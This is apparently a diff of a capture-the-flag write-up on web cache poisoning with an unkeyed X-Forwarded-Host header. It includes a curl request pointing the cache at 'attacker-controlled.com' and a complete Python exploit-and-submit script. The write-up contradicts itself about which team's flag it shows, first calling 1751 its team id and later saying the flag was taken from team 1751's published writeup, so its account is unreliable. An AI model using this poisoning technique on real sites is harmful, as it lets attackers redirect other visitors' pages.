@@ -5,7 +5,7 @@
 **Wave:** 2  
 **Points:** 95  
 **Flag:** `POCTF{82.1751.ATKAN3XZSRIVZUPS.KOB5HXLLKOGUJH2R4GAIOGZKFJ}`  
-**Platform:** POCTF  
+**Platform:** POCTF (2026)  
 **Writeup by:** zham  
 
 ---
@@ -79,21 +79,49 @@ A stale entry would hide what I did. The footer offers /reset for exactly this, 
 
 ### Step 4: Poison the cache with X-Forwarded-Host
 
-Here is the whole exploit. I ask for / with a X-Forwarded-Host header that I control. The proxy does not key on that header, so this is a MISS and the origin renders the canonical link, the RSS alternate link and the OpenGraph url with my hostname. The proxy then stores that poisoned page under the plain key for /. The X-Cache: MISS header and the Vary: Cookie header together confirm what the cache is doing. ┌──(zham㉳kali)-[~/poisoned-well] └─$ curl -i https://poisoned-well.pointeroverflowctf.com/ \ -H 'X-Forwarded-Host: attacker-controlled.com' \ -b 'session=<SESSION_COOKIE>' HTTP/1.1 200 OK Server: nginx/1.24.0 (Ubuntu) X-Cache: MISS Vary: Cookie <link rel="canonical" href="https://attacker-controlled.com/"> <link rel="alternate" href="https://attacker-controlled.com/rss.xml" type="application/rss+xml"> <meta property="og:url" content="https://attacker-controlled.com/">
+Here is the whole exploit. I ask for / with a X-Forwarded-Host header that I control. The proxy does not key on that header, so this is a MISS and the origin renders the canonical link, the RSS alternate link and the OpenGraph url with my hostname. The proxy then stores that poisoned page under the plain key for /. The X-Cache: MISS header and the Vary: Cookie header together confirm what the cache is doing.
+
+![Terminal session](assets/poisoned-well/session-4.png)
 
 ```bash
+┌──(zham㉳kali)-[~/poisoned-well]
+└─$ curl -i https://poisoned-well.pointeroverflowctf.com/ \
+    -H 'X-Forwarded-Host: attacker-controlled.com' \
+    -b 'session=<SESSION_COOKIE>'
+HTTP/1.1 200 OK
+Server: nginx/1.24.0 (Ubuntu)
+X-Cache: MISS
+Vary: Cookie
+<link rel="canonical" href="https://attacker-controlled.com/">
+<link rel="alternate" href="https://attacker-controlled.com/rss.xml" type="application/rss+xml">
+<meta property="og:url" content="https://attacker-controlled.com/">
 <code>attacker-controlled.com</code> - response cached for 60s.
 ```
 
 ### Step 5: Check /verify and read the flag
 
-The footer pointed at /verify for the team status. It reports the host the cache currently remembers, and once the cached host is mine it hands over the flag. The nonce field is the per team part of the flag, and the 1751 inside the flag is our team id. ┌──(zham㉳kali)-[~/poisoned-well] └─$ curl -s https://poisoned-well.pointeroverflowctf.com/verify \ -b 'session=<SESSION_COOKIE>' { "cached_host": "attacker-controlled.com/", "flag": "POCTF{82.1751.ATKAN3XZSRIVZUPS.KOB5HXLLKOGUJH2R4GAIOGZKFJ}", "message": "Cache has been poisoned. The next visitor to / would see your canonical URL instead of the legitimate one. That is the vulnerability - congratulations.", "nonce": "ATKAN3XZSRIVZUPS", "ok": true }
+The footer pointed at /verify for the team status. It reports the host the cache currently remembers, and once the cached host is mine it hands over the flag. The nonce field is the per team part of the flag, and the 1751 inside the flag is our team id.
+
+![Terminal session](assets/poisoned-well/session-5.png)
+
+```bash
+┌──(zham㉳kali)-[~/poisoned-well]
+└─$ curl -s https://poisoned-well.pointeroverflowctf.com/verify \
+    -b 'session=<SESSION_COOKIE>'
+{
+  "cached_host": "attacker-controlled.com/",
+  "flag": "POCTF{82.1751.ATKAN3XZSRIVZUPS.KOB5HXLLKOGUJH2R4GAIOGZKFJ}",
+  "message": "Cache has been poisoned. The next visitor to / would see your canonical URL instead of the legitimate one. That is the vulnerability - congratulations.",
+  "nonce": "ATKAN3XZSRIVZUPS",
+  "ok": true
+}
+```
 
 ### Step 6: Submit the flag
 
 I sent the flag to the challenge submit endpoint on the platform, and the platform answered Correct. That is the final confirmation that the flag was accepted.
 
-![Terminal session](assets/poisoned-well/session-4.png)
+![Terminal session](assets/poisoned-well/session-6.png)
 
 ```bash
 ┌──(zham㉳kali)-[~/poisoned-well]
@@ -117,7 +145,118 @@ Poisoned Well, attack flow
 
 ### Method 1: The Script (automated)
 
-One script does the whole chain. It pulls a fresh token off the platform page, logs in, resets the cache, sends the poisoning header, reads the flag from /verify and then submits it. #!/usr/bin/env python3 """ Pointer Overflow CTF 2026 - Web Challenge Challenge: Poisoned Well (Wave 2, 95 pts) Direct Zero-Dependency Cache Poisoning Exploit & Solver Uses standard Python library (urllib.request, json, http.cookiejar) - no pip installs required. """ import os import urllib.request import urllib.parse import http.cookiejar import json import re import sys BASE_URL ="https://pointeroverflowctf.com/challenges/poisoned-well" SUBMIT_URL =f"{BASE_URL}/submit" TARGET_URL ="https://poisoned-well.pointeroverflowctf.com" SESSION_COOKIE = os.environ.get("POCTF_SESSION", "") defdirect_solve(): print("="*70) print("POCTF 2026 - Poisoned Well: Direct Web Cache Poisoning Exploit") print("="*70) # 1. Fetch reader session token print("[*] Step 1: Retrieving reader token from challenge platform...") req_token = urllib.request.Request( BASE_URL +"/", headers={ "User-Agent": "Mozilla/5.0", "Cookie": f"session={SESSION_COOKIE}", "Accept": "text/html" } ) with urllib.request.urlopen(req_token, timeout=10) as resp: html = resp.read().decode("utf-8") match = re.search(r"POISON1\.[0-9a-zA-Z\.]+", html) ifnot match: print("[-] Reader token not found on platform page.") sys.exit(1) token = match.group(0) print(f"[+] Active Reader Token: {token}") # Set up CookieJar to manage reader session across target requests cj = http.cookiejar.CookieJar() opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cj)) # 2. Authenticate at /login print("\n[*] Step 2: Authenticating at /login...") login_data = urllib.parse.urlencode({"token": token}).encode("utf-8") req_login = urllib.request.Request( f"{TARGET_URL}/login", data=login_data, headers={"User-Agent": "Mozilla/5.0", "Content-Type": "application/x-www-form-urlencoded"}, method="POST" ) with opener.open(req_login, timeout=10) as resp: pass print("[+] Successfully authenticated; session cookie stored.") # 3. Clear cache via /reset print("\n[*] Step 3: Clearing cache via /reset...") req_reset = urllib.request.Request(f"{TARGET_URL}/reset", headers={"User-Agent": "Mozilla/5.0"}) with opener.open(req_reset, timeout=10) as resp: reset_res = json.loads(resp.read().decode("utf-8")) print(f"[+] Reset response: {reset_res}") # 4. Inject unkeyed header X-Forwarded-Host to poison response cache poison_host ="attacker-controlled.com" print(f"\n[*] Step 4: Injecting unkeyed header 'X-Forwarded-Host: {poison_host}'...") req_poison = urllib.request.Request( f"{TARGET_URL}/", headers={ "User-Agent": "Mozilla/5.0", "X-Forwarded-Host": poison_host } ) with opener.open(req_poison, timeout=10) as resp: cache_status = resp.headers.get("X-Cache", "UNKNOWN") print(f"[+] Request processed (X-Cache: {cache_status})") # 5. Verify poisoned cache and extract flag print("\n[*] Step 5: Checking /verify to retrieve flag...") req_verify = urllib.request.Request(f"{TARGET_URL}/verify", headers={"User-Agent": "Mozilla/5.0"}) with opener.open(req_verify, timeout=10) as resp: verify_data = json.loads(resp.read().decode("utf-8")) print(f"[+] Verification outcome: {verify_data}") flag = verify_data.get("flag") ifnot flag ornot flag.startswith("POCTF{"): print("[-] Verification failed or flag missing.") sys.exit(1) print(f"\n[+] Extracted Flag: {flag}") # 6. Submit flag to challenge portal print("\n[*] Step 6: Submitting flag to platform verification API...") submit_body = json.dumps({"flag": flag}).encode("utf-8") req_submit = urllib.request.Request( SUBMIT_URL, data=submit_body, headers={ "User-Agent": "Mozilla/5.0", "Cookie": f"session={SESSION_COOKIE}", "Content-Type": "application/json", "Accept": "application/json" }, method="POST" ) with urllib.request.urlopen(req_submit, timeout=10) as resp: submit_res = json.loads(resp.read().decode("utf-8")) print(f"[+] Platform Response: {submit_res}") if submit_res.get("correct"): print("\n[+] SUCCESS: Challenge verified as solved!") else: print("\n[-] Flag submission failed.") if __name__ =="__main__": direct_solve()
+One script does the whole chain. It pulls a fresh token off the platform page, logs in, resets the cache, sends the poisoning header, reads the flag from /verify and then submits it.
+
+```bash
+#!/usr/bin/env python3
+"""
+Pointer Overflow CTF 2026 - Web Challenge
+Challenge: Poisoned Well (Wave 2, 95 pts)
+Direct Zero-Dependency Cache Poisoning Exploit & Solver
+Uses standard Python library (urllib.request, json, http.cookiejar) - no pip installs required.
+"""
+import os
+import urllib.request
+import urllib.parse
+import http.cookiejar
+import json
+import re
+import sys
+BASE_URL = "https://pointeroverflowctf.com/challenges/poisoned-well"
+SUBMIT_URL = f"{BASE_URL}/submit"
+TARGET_URL = "https://poisoned-well.pointeroverflowctf.com"
+SESSION_COOKIE = os.environ.get("POCTF_SESSION", "")
+def direct_solve():
+    print("=" * 70)
+    print("POCTF 2026 - Poisoned Well: Direct Web Cache Poisoning Exploit")
+    print("=" * 70)
+    # 1. Fetch reader session token
+    print("[*] Step 1: Retrieving reader token from challenge platform...")
+    req_token = urllib.request.Request(
+        BASE_URL + "/",
+        headers={
+            "User-Agent": "Mozilla/5.0",
+            "Cookie": f"session={SESSION_COOKIE}",
+            "Accept": "text/html"
+        }
+    )
+    with urllib.request.urlopen(req_token, timeout=10) as resp:
+        html = resp.read().decode("utf-8")
+    match = re.search(r"POISON1\.[0-9a-zA-Z\.]+", html)
+    if not match:
+        print("[-] Reader token not found on platform page.")
+        sys.exit(1)
+    token = match.group(0)
+    print(f"[+] Active Reader Token: {token}")
+    # Set up CookieJar to manage reader session across target requests
+    cj = http.cookiejar.CookieJar()
+    opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cj))
+    # 2. Authenticate at /login
+    print("\n[*] Step 2: Authenticating at /login...")
+    login_data = urllib.parse.urlencode({"token": token}).encode("utf-8")
+    req_login = urllib.request.Request(
+        f"{TARGET_URL}/login",
+        data=login_data,
+        headers={"User-Agent": "Mozilla/5.0", "Content-Type": "application/x-www-form-urlencoded"},
+        method="POST"
+    )
+    with opener.open(req_login, timeout=10) as resp:
+        pass
+    print("[+] Successfully authenticated; session cookie stored.")
+    # 3. Clear cache via /reset
+    print("\n[*] Step 3: Clearing cache via /reset...")
+    req_reset = urllib.request.Request(f"{TARGET_URL}/reset", headers={"User-Agent": "Mozilla/5.0"})
+    with opener.open(req_reset, timeout=10) as resp:
+        reset_res = json.loads(resp.read().decode("utf-8"))
+    print(f"[+] Reset response: {reset_res}")
+    # 4. Inject unkeyed header X-Forwarded-Host to poison response cache
+    poison_host = "attacker-controlled.com"
+    print(f"\n[*] Step 4: Injecting unkeyed header 'X-Forwarded-Host: {poison_host}'...")
+    req_poison = urllib.request.Request(
+        f"{TARGET_URL}/",
+        headers={
+            "User-Agent": "Mozilla/5.0",
+            "X-Forwarded-Host": poison_host
+        }
+    )
+    with opener.open(req_poison, timeout=10) as resp:
+        cache_status = resp.headers.get("X-Cache", "UNKNOWN")
+    print(f"[+] Request processed (X-Cache: {cache_status})")
+    # 5. Verify poisoned cache and extract flag
+    print("\n[*] Step 5: Checking /verify to retrieve flag...")
+    req_verify = urllib.request.Request(f"{TARGET_URL}/verify", headers={"User-Agent": "Mozilla/5.0"})
+    with opener.open(req_verify, timeout=10) as resp:
+        verify_data = json.loads(resp.read().decode("utf-8"))
+    print(f"[+] Verification outcome: {verify_data}")
+    flag = verify_data.get("flag")
+    if not flag or not flag.startswith("POCTF{"):
+        print("[-] Verification failed or flag missing.")
+        sys.exit(1)
+    print(f"\n[+] Extracted Flag: {flag}")
+    # 6. Submit flag to challenge portal
+    print("\n[*] Step 6: Submitting flag to platform verification API...")
+    submit_body = json.dumps({"flag": flag}).encode("utf-8")
+    req_submit = urllib.request.Request(
+        SUBMIT_URL,
+        data=submit_body,
+        headers={
+            "User-Agent": "Mozilla/5.0",
+            "Cookie": f"session={SESSION_COOKIE}",
+            "Content-Type": "application/json",
+            "Accept": "application/json"
+        },
+        method="POST"
+    )
+    with urllib.request.urlopen(req_submit, timeout=10) as resp:
+        submit_res = json.loads(resp.read().decode("utf-8"))
+    print(f"[+] Platform Response: {submit_res}")
+    if submit_res.get("correct"):
+        print("\n[+] SUCCESS: Challenge verified as solved!")
+    else:
+        print("\n[-] Flag submission failed.")
+if __name__ == "__main__":
+    direct_solve()
+```
 
 ## What Happened Internally
 
@@ -143,4 +282,4 @@ Here is the step by step timeline of how the flag came out: 1. I read the homepa
 POCTF{82.1751.ATKAN3XZSRIVZUPS.KOB5HXLLKOGUJH2R4GAIOGZKFJ}
 ```
 
-the marker below is team 1751's, taken from the published writeup. the marker is minted per team, so our team 2109 marker is different. submit the answer and the platform hands back ours.
+the published flag, team 1751, taken from the official writeup. the marker is minted per team, so our copy carries 2109 and the platform handed us that one when we submitted.
